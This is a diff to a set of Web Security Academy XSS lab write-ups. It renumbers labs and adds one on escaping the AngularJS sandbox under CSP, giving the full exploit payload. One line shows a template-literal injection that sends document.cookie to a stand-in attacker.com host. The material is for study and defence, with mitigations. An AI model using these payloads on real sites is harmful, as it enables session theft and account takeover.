@@ -479,7 +479,7 @@ Real-World Impact:
 
 · Escaping quotes and backslashes is not enough if the surrounding HTML tags are not properly sanitized. Attackers can break out of the script tag to execute code.
 
-## 🧪 Lab 20: Reflected XSS into a template literal with angle brackets, single, double quotes, backslash and backticks Unicode-escaped
+## 🧪 Lab 19: Reflected XSS into a template literal with angle brackets, single, double quotes, backslash and backticks Unicode-escaped
 
 **Concept:** 
 The application reflects user input inside a JavaScript template literal (e.g., `var searchTerm = \`YOUR_INPUT\`;`). It blocks or escapes almost all special characters including `<`, `>`, `'`, `"`, `\`, and backticks (`` ` ``). However, it fails to block the `${}` syntax, which allows JavaScript evaluation within template literals.
@@ -501,7 +501,7 @@ Real-World Impact:
 
 · Modern web applications heavily use template literals. Attackers can exploit this by injecting expressions like ${fetch('https://attacker.com/?c='+document.cookie)} to steal user sessions without using traditional HTML tags.
 
-## 🧪 Lab 21: Exploiting cross-site scripting to steal cookies
+## 🧪 Lab 20: Exploiting cross-site scripting to steal cookies
 
 **Concept:** 
 Stored XSS vulnerability in the blog comment section. A simulated victim views all comments. Since Burp Collaborator is unavailable in Community Edition and external interactions are blocked, we use a CSRF-like fetch request from the victim's browser to post their `document.cookie` as a new comment on the site itself.
@@ -541,7 +541,7 @@ Real-World Impact:
 · Mitigation: Always set HttpOnly on session cookies to block JavaScript access, and enforce SameSite attributes.
 
 
-## 🧪 Lab 22: Exploiting XSS to bypass CSRF defenses
+## 🧪 Lab 21: Exploiting XSS to bypass CSRF defenses
 
 **Concept:** 
 The application has a Stored XSS vulnerability in blog comments and a CSRF-protected email change endpoint (`/my-account/change-email`). Normally, CSRF tokens prevent cross-origin attacks because attackers cannot read responses due to Same-Origin Policy. However, because XSS executes in the same origin, the malicious script can fetch the `/my-account` page, extract the valid `csrf` token, and submit a forged state-changing request.
@@ -580,7 +580,7 @@ Real-World Impact:
 · Mitigation: Fix the XSS (output encoding, CSP), use SameSite cookies, and require password confirmation for sensitive actions.
 
 
-## 🧪 Lab 23: Reflected XSS with AngularJS sandbox escape without strings (Expert Level)
+## 🧪 Lab 22: Reflected XSS with AngularJS sandbox escape without strings (Expert Level)
 
 Concept: 
 The application uses AngularJS (legacy 1.x) and reflects user input inside an AngularJS expression context. To solve the lab, we must escape the AngularJS sandbox and execute alert():
@@ -634,3 +634,48 @@ Key Takeaway:
 
 · Blacklisting quotes (', ") does not prevent code execution; fromCharCode() and constructor chains can bypass string restrictions.
 · Client-side sandboxes are not a security boundary. Migrating away from legacy AngularJS is mandatory.
+
+
+## 🧪 Lab 23: Reflected XSS with AngularJS sandbox escape and CSP (Expert Level)
+
+Concept: 
+The application uses AngularJS and enforces a strict Content Security Policy (CSP) that blocks inline <script> tags. To execute JavaScript and alert document.cookie, we must bypass both CSP and the AngularJS sandbox without user interaction.
+
+Methodology:
+
+    Identified AngularJS directives are evaluated in the reflected search parameter.
+    Used an <input> element with the ng-focus directive to bypass CSP (no <script> tag required).
+    Appended #x to the URL to auto-focus the input element on load, triggering ng-focus without user interaction.
+    Used $event.composedPath() (or .path) to obtain an array ending with the window object, escaping sandbox restrictions.
+    Passed the expression into AngularJS's orderBy filter to force evaluation.
+    Used (z=alert)(document.cookie) assignment trick to call alert.
+
+
+
+Payload Used (in Exploit Server Body):
+```html
+<script>
+location='https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cinput%20id=x%20ng-focus=$event.composedPath()|orderBy:%27(z=alert)(document.cookie)%27%3E#x';
+</script>
+You sent
+Decoded Reflected Payload:
+<input id=x ng-focus=$event.composedPath()|orderBy:'(z=alert)(document.cookie)'>#x
+You sent
+Explanation:
+
+· CSP Bypass: ng-focus is an AngularJS directive, not an inline script tag, so CSP allows it.
+· Auto Trigger: #x in the URL forces browser focus onto id="x".
+· Sandbox Escape: $event.composedPath() leaks the window object reference.
+· Filter Execution: orderBy evaluates the expression (z=alert)(document.cookie), executing alert(document.cookie).
+
+Real-World Impact:
+
+· Legacy AngularJS apps can be exploited even under strict CSP.
+· Allows zero-click session cookie theft, leading to Account Takeover (ATO).
+· Demonstrates that client-side sandboxes and CSP are not sufficient if the underlying framework is outdated or user input is insecurely reflected.
+
+Mitigation:
+
+· Migrate away from legacy AngularJS (1.x).
+· Use a strict CSP with nonces/hashes and avoid unsafe-eval/unsafe-inline.
+· Properly encode and sanitize reflected user inputs.
